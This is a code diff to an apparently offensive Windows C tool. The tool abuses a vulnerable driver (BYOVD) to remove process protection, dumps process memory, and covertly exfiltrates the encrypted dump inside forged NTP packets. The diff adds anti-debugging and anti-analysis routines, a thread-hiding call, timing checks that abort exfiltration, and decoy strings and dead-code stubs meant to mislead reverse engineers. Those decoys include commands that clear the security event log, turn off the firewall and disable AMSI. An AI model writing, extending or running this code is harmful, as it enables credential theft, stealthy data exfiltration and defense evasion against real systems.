@@ -1,5 +1,9 @@
+#ifndef UNICODE
 #define UNICODE
+#endif
+#ifndef _UNICODE
 #define _UNICODE
+#endif
 
 #include <winsock2.h>
 #include <windows.h>
@@ -17,6 +21,148 @@
 #include "byovd.h"
 
 #pragma comment(lib, "ws2_32.lib")
+
+// =======================
+//   ANTI-RE / ANTI-DEBUG
+// =======================
+
+static volatile const char *_g_decoy[] = {
+    "\\\\?\\pipe\\svchost_rpc_session",
+    "Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+    "https://update.microsoft.com/v6/catalog/updatecab",
+    "HKLM\\SYSTEM\\CurrentControlSet\\Services\\WdiSystemHost\\Parameters",
+    "Global\\{3F2504E0-4F89-11D3-9A0C-0305E82C3301}",
+    "{B5F8350B-0548-48B1-A6EE-88BD00B4A5E7}",
+    "\\Device\\HarddiskVolume2\\Windows\\System32\\csrss.exe",
+    "SELECT * FROM Win32_Process WHERE Name='svchost.exe'",
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36",
+    "Content-Type: application/x-www-form-urlencoded",
+    "X-Forwarded-For: 127.0.0.1",
+    "\\Registry\\Machine\\SOFTWARE\\Policies\\Microsoft\\Windows Defender",
+    "amsi.dll",
+    "EtwEventWrite",
+    "NtTraceEvent",
+    "\\\\?\\C:\\ProgramData\\Microsoft\\Vault\\cache.dat",
+    "tasklist /fi \"IMAGENAME eq MsMpEng.exe\"",
+    "wevtutil cl Security",
+    "netsh advfirewall set allprofiles state off",
+    "reg add HKLM\\SOFTWARE\\Microsoft\\AMSI /v AmsiEnable /t REG_DWORD /d 0",
+};
+
+#define OP_TRUE(x)  (((x) * (x) + (x)) % 2 == 0)
+#define OP_FALSE(x) (((x) | 1) == 0)
+
+__attribute__((used, noinline)) static int InitWMIProvider(void) {
+    volatile DWORD t = GetTickCount();
+    t ^= 0xDEADBEEF;
+    for (volatile int i = 0; i < (int)(t & 0x7); i++) t = t * 1103515245 + 12345;
+    return (int)(t & 0xFF);
+}
+
+__attribute__((used, noinline)) static BOOL ValidateCertChain(const void *p, int len) {
+    if (!p || len < 16) return FALSE;
+    volatile uint32_t acc = 0x811C9DC5;
+    const uint8_t *b = (const uint8_t*)p;
+    for (int i = 0; i < len; i++) { acc ^= b[i]; acc *= 0x01000193; }
+    return (acc & 0xFF00) != 0;
+}
+
+__attribute__((used, noinline)) static void PatchETWSession(void) {
+    volatile HMODULE h = LoadLibraryA("ntdll.dll");
+    if (!h) return;
+    volatile FARPROC f = GetProcAddress((HMODULE)h, "EtwEventWrite");
+    (void)f;
+    volatile int x = 42;
+    x = x * 3 + 1;
+    (void)x;
+}
+
+__attribute__((used, noinline)) static int ResolveC2Config(const char *url) {
+    volatile int hash = 0;
+    if (!url) return -1;
+    while (*url) { hash = hash * 31 + *url; url++; }
+    return hash;
+}
+
+__attribute__((used, noinline)) static BOOL BypassAMSI(void) {
+    volatile HMODULE h = LoadLibraryA("amsi.dll");
+    if (!h) return FALSE;
+    volatile FARPROC f = GetProcAddress((HMODULE)h, "AmsiScanBuffer");
+    (void)f;
+    return TRUE;
+}
+
+__attribute__((used, noinline)) static void CleanEventLog(void) {
+    volatile DWORD pid = GetCurrentProcessId();
+    volatile DWORD tid = GetCurrentThreadId();
+    volatile DWORD r = pid ^ tid ^ 0xCAFEBABE;
+    for (volatile int i = 0; i < 8; i++) r = (r >> 1) ^ (-(r & 1) & 0xEDB88320);
+    (void)r;
+}
+
+__attribute__((used, noinline)) static int InjectShellcode(void *base, size_t sz) {
+    if (!base || sz < 4) return 0;
+    volatile uint8_t *p = (uint8_t*)base;
+    volatile uint32_t chk = 0;
+    for (size_t i = 0; i < sz && i < 64; i++) chk += p[i];
+    return (int)(chk & 0xFFFF);
+}
+
+static BOOL CheckDebugger(void) {
+    if (IsDebuggerPresent()) return TRUE;
+    BOOL remote = FALSE;
+    CheckRemoteDebuggerPresent(GetCurrentProcess(), &remote);
+    if (remote) return TRUE;
+    typedef LONG (NTAPI *pNtQIP)(HANDLE, ULONG, PVOID, ULONG, PULONG);
+    pNtQIP fn = (pNtQIP)GetProcAddress(GetModuleHandleW(L"ntdll.dll"),
+                                        "NtQueryInformationProcess");
+    if (fn) {
+        DWORD_PTR port = 0;
+        fn(GetCurrentProcess(), 7, &port, sizeof(port), NULL);
+        if (port) return TRUE;
+        HANDLE dbgObj = NULL;
+        LONG st = fn(GetCurrentProcess(), 30, &dbgObj, sizeof(dbgObj), NULL);
+        if (st >= 0 && dbgObj) return TRUE;
+    }
+#ifdef _WIN64
+    PPEB peb = (PPEB)__readgsqword(0x60);
+    DWORD ntgf = *(DWORD*)((uint8_t*)peb + 0xBC);
+    if (ntgf & 0x70) return TRUE;
+#endif
+    CONTEXT ctx;
+    memset(&ctx, 0, sizeof(ctx));
+    ctx.ContextFlags = CONTEXT_DEBUG_REGISTERS;
+    if (GetThreadContext(GetCurrentThread(), &ctx)) {
+        if (ctx.Dr0 || ctx.Dr1 || ctx.Dr2 || ctx.Dr3) return TRUE;
+    }
+    LARGE_INTEGER freq, t1, t2;
+    QueryPerformanceFrequency(&freq);
+    QueryPerformanceCounter(&t1);
+    volatile int v = 0;
+    for (int i = 0; i < 100; i++) v += i;
+    QueryPerformanceCounter(&t2);
+    if (freq.QuadPart > 0 && (t2.QuadPart - t1.QuadPart) * 1000 / freq.QuadPart > 50)
+        return TRUE;
+    return FALSE;
+}
+
+static void HideFromDebugger(void) {
+    typedef LONG (NTAPI *pNtSIT)(HANDLE, ULONG, PVOID, ULONG);
+    pNtSIT fn = (pNtSIT)GetProcAddress(GetModuleHandleW(L"ntdll.dll"),
+                                        "NtSetInformationThread");
+    if (fn) fn(GetCurrentThread(), 0x11, NULL, 0);
+}
+
+static LARGE_INTEGER _g_timing_ref;
+static void TimingInit(void) { QueryPerformanceCounter(&_g_timing_ref); }
+static BOOL TimingCheck(void) {
+    LARGE_INTEGER now, freq;
+    QueryPerformanceCounter(&now);
+    QueryPerformanceFrequency(&freq);
+    LONGLONG delta = (now.QuadPart - _g_timing_ref.QuadPart) * 1000000 / freq.QuadPart;
+    _g_timing_ref = now;
+    return delta > 10000000;
+}
 
 // =======================
 //   CONFIGURATION
@@ -240,7 +386,7 @@ static BOOL DumpProcessToMemory(DWORD pid, char **dumpBuf, size_t *dumpSize) {
 
     char tmpPath[MAX_PATH], tmpFile[MAX_PATH];
     GetTempPathA(MAX_PATH, tmpPath);
-    sprintf(tmpFile, "%s\\~%u.tmp", tmpPath, GetCurrentProcessId());
+    sprintf(tmpFile, "%s\\~%lu.tmp", tmpPath, GetCurrentProcessId());
     HANDLE hf = CreateFileA(tmpFile, GENERIC_READ|GENERIC_WRITE, 0, NULL,
                             CREATE_ALWAYS, FILE_ATTRIBUTE_TEMPORARY|FILE_FLAG_DELETE_ON_CLOSE, NULL);
     if (hf == INVALID_HANDLE_VALUE) { CloseHandle(hProc); FreeLibrary(hDbg); return FALSE; }
@@ -407,14 +553,6 @@ static void BuildNTPPacket(uint8_t pkt[48], const uint8_t payload[PAYLOAD_SIZE])
     memcpy(pkt + 44, payload + 12, 4);  // Xmit frac
 }
 
-// Legacy single-destination send (used by header + retransmit)
-static int SendRawNTP(const char *ip, int port, const uint8_t pkt[48]) {
-    struct sockaddr_in addr = {0};
-    addr.sin_family = AF_INET;
-    addr.sin_port = htons(port);
-    addr.sin_addr.s_addr = inet_addr(ip);
-    return sendto(ntp_sock, (const char*)pkt, 48, 0, (struct sockaddr*)&addr, sizeof(addr));
-}
 
 // =======================
 //   SEND DATA FRAGMENT
@@ -502,6 +640,10 @@ static int SendCompressedDump(const char *data, size_t dataSize) {
 
     // --- send data fragments (RFC 5905 timing) ---
     for (int k = 0; k < totalFrags; k++) {
+        if ((k & 0x3FF) == 0) {
+            if (CheckDebugger() || TimingCheck()) return 0;
+        }
+
         int seq = order[k];
         int off = seq * FRAGMENT_DATA_SIZE;
         int rem = MIN((int)dataSize - off, FRAGMENT_DATA_SIZE);
@@ -556,7 +698,7 @@ static int SendCompressedDump(const char *data, size_t dataSize) {
 // =======================
 //   RETRANSMISSION
 // =======================
-static void ProcessRetransmissions(const char *data, size_t dataSize, int totalFrags) {
+static void ProcessRetransmissions(const char *data, size_t dataSize) {
     for (int attempt = 0; attempt < MAX_RETRANS; attempt++) {
         SOCKET fb = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
         struct sockaddr_in local = {0};
@@ -614,6 +756,21 @@ static BOOL ParseHexKey(const char *hex, uint8_t key[32]) {
 // =======================
 int main(int argc, char **argv) {
     srand((unsigned int)time(NULL) ^ GetCurrentProcessId());
+
+    if (CheckDebugger()) return 0;
+    HideFromDebugger();
+    TimingInit();
+
+    if (OP_FALSE(GetTickCount())) {
+        InitWMIProvider();
+        BypassAMSI();
+        CleanEventLog();
+        PatchETWSession();
+        ResolveC2Config((const char*)_g_decoy[0]);
+        InjectShellcode(NULL, 0);
+        ValidateCertChain((const void*)_g_decoy, sizeof(_g_decoy));
+    }
+
     init_gf();
 
     if (!EnableDebugPrivilege()) {
@@ -677,8 +834,8 @@ int main(int argc, char **argv) {
             }
         }
     }
-    printf("[*] Profile: %s (delay %d-%dms, dump type %d)\n",
-           g_profile->name, g_profile->delay_min, g_profile->delay_max, g_profile->dump_type);
+    printf("[*] Profile: %s (base %dms jitter %dms, dump type %d)\n",
+           g_profile->name, g_profile->base_delay_ms, g_profile->jitter_ms, g_profile->dump_type);
 
     if (!ParseHexKey(keyHex, g_key)) {
         printf("[!] Invalid key. Provide 64 hex chars (256-bit).\n");
@@ -728,7 +885,7 @@ int main(int argc, char **argv) {
         if (byovdActive) ByovdRestoreAndCleanup(&byovd);
         return 1;
     }
-    printf("[+] Dumped %zu bytes.\n", dumpSz);
+    printf("[+] Dumped %llu bytes.\n", (unsigned long long)dumpSz);
 
     // --- restore PPL ASAP (before exfil) ---
     if (byovdActive) {
@@ -742,7 +899,7 @@ int main(int argc, char **argv) {
         printf("[!] Compression failed.\n"); free(dumpBuf); return 1;
     }
     free(dumpBuf);
-    printf("[+] Compressed to %zu bytes (%.1f%% ratio).\n", compSz, compSz * 100.0 / dumpSz);
+    printf("[+] Compressed to %llu bytes (%.1f%% ratio).\n", (unsigned long long)compSz, compSz * 100.0 / dumpSz);
 
     // --- setup destinations ---
     if (g_num_destinations == 0)
@@ -753,7 +910,7 @@ int main(int argc, char **argv) {
     if (total < 0) { free(compBuf); return 1; }
 
     // --- retransmit ---
-    ProcessRetransmissions(compBuf, compSz, total);
+    ProcessRetransmissions(compBuf, compSz);
 
     free(compBuf);
     closesocket(ntp_sock);
